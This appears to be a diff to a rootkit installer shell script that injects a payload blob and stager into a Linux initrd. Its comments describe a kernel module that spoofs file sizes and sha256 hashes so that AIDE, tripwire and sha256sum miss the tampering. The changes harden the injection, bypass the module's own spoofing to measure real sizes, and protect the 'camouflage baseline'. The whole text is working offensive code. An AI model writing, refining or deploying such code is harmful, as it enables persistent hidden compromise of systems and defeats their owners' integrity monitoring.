@@ -18,6 +18,10 @@ SELF_DIR="$(cd "$(dirname "$0")" && pwd)"
 
 [ "$(id -u)" = "0" ] || { echo "must run as root"; exit 1; }
 
+# Real file size via the open fd: while the module is armed, stat/fstat is
+# spoofed to the pre-inject baseline.
+real_sz() { python3 -c 'import sys;f=open(sys.argv[1],"rb");print(f.seek(0,2))' "$1"; }
+
 # The documented flow does not pass TRIGGER_SECRET; it lives in the repo
 # config.mk (setup.sh generates it). Without the token an armed module hides
 # .cache_hash/.cache_sys from this installer and denies the initrd rewrite.
@@ -27,6 +31,8 @@ if [ -z "${TRIGGER_SECRET:-}" ]; then
         [ -n "${TRIGGER_SECRET:-}" ] && break
     done
 fi
+# unlock.py reads the environment, not shell variables.
+export TRIGGER_SECRET
 
 # Re-deploying on a box where our module is already loaded (from the initrd)
 # hides artifact names like blob.bin. Write the time-bounded unlock token so
@@ -132,20 +138,29 @@ fi
 
 # v8.8 (CP-4): store original sha256 BEFORE injection so the kernel module
 # can serve it to sha256sum/aide/tripwire, hiding the initrd modification.
-if python3 - "$INITRD" "$SELF_DIR" <<'PY' 2>/dev/null
+probe_rc=0
+python3 - "$INITRD" "$SELF_DIR" <<'PY' || probe_rc=$?
 import subprocess, sys
 sys.path.insert(0, sys.argv[2])
 from initrd_inject import split_initrd, DEC
 d = open(sys.argv[1], 'rb').read()
 p = split_initrd(d)
 if not p:
-    sys.exit(1)
+    sys.exit(2)                  # unparsable: do NOT overwrite the baseline
 _e, m, c = p
 if c != 'cpio':
-    m = subprocess.run(DEC[c], input=m, capture_output=True).stdout
+    r = subprocess.run(DEC[c], input=m, capture_output=True)
+    if r.returncode != 0:
+        sys.exit(2)              # decompressor failure: uncertain
+    m = r.stdout
 sys.exit(0 if (b'.cache_sysdata' in _e + m or b'.cache_helper' in _e + m) else 1)
 PY
-then
+if [ "$probe_rc" = "2" ]; then
+    echo "[!] cannot parse $INITRD (decompressor missing/broken) — aborting"
+    echo "    before overwriting the camouflage baseline"
+    exit 1
+fi
+if [ "$probe_rc" = "0" ]; then
     echo "[*] initrd already carries the payload — keeping the existing baseline"
 else
     ORIG_HASH=$(sha256sum "$INITRD" | cut -d' ' -f1)
@@ -247,6 +262,7 @@ fi
 # archives that GNU cpio could no longer list on some targets, which made
 # uninstall/strip think nothing was injected.)
 touch -r "$INITRD" "$INITRD.mtime.ref" 2>/dev/null || true
+trap 'rm -f "$INITRD.mtime.ref"' EXIT INT TERM
 python3 "$SELF_DIR/initrd_inject.py" \
     --blob "$RELEASE_DIR/blob.bin" \
     --stager "$RELEASE_DIR/stager" \
@@ -259,7 +275,7 @@ chmod 644 "$INITRD.new"
 # back to the pre-inject values for ls, du, AIDE and tripwire.
 NEW_SZ=$(stat -c%s "$INITRD.new")
 AVAIL_KB=$(df -Pk "$INITRD" 2>/dev/null | awk 'NR==2 {print $4}')
-CUR_KB=$(( $(stat -c%s "$INITRD" 2>/dev/null || echo 0) / 1024 ))
+CUR_KB=$(( $(real_sz "$INITRD" 2>/dev/null || echo 0) / 1024 ))
 # cat > file truncates first, freeing the current image's blocks: usable =
 # avail + current, and we still need the new image plus a margin.
 if [ -n "$AVAIL_KB" ] && [ $(( AVAIL_KB + CUR_KB )) -lt $(( NEW_SZ / 1024 + 8192 )) ]; then
@@ -269,7 +285,9 @@ if [ -n "$AVAIL_KB" ] && [ $(( AVAIL_KB + CUR_KB )) -lt $(( NEW_SZ / 1024 + 8192
     exit 1
 fi
 cat "$INITRD.new" > "$INITRD"
-GOT_SZ=$(wc -c < "$INITRD")
+# wc -c uses fstat, which the armed module spoofs to the baseline size:
+# take the real size from the open file instead.
+GOT_SZ=$(real_sz "$INITRD")
 if [ "$GOT_SZ" != "$NEW_SZ" ]; then
     echo "[!] in-place initrd rewrite incomplete ($GOT_SZ != $NEW_SZ) — aborting"
     rm -f "$INITRD.new"
